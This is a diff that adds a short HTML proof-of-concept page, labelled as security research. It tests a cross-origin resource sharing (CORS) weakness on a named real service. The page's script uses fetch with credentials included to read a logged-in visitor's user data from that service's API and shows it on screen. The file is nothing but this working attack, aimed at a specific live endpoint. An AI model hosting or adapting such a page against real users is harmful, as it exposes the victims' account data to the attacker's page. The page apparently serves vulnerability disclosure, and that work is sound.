@@ -1,0 +1,22 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <title>CORS PoC - Security Research</title>
+</head>
+<body>
+  <h2>CORS PoC Test</h2>
+  <pre id="output">Fetching...</pre>
+  <script>
+    fetch("https://api.teleboy.ch/user", {
+      credentials: "include"
+    })
+    .then(r => r.json())
+    .then(data => {
+      document.getElementById("output").textContent = JSON.stringify(data, null, 2);
+    })
+    .catch(e => {
+      document.getElementById("output").textContent = "Error: " + e;
+    });
+  </script>
+</body>
+</html>
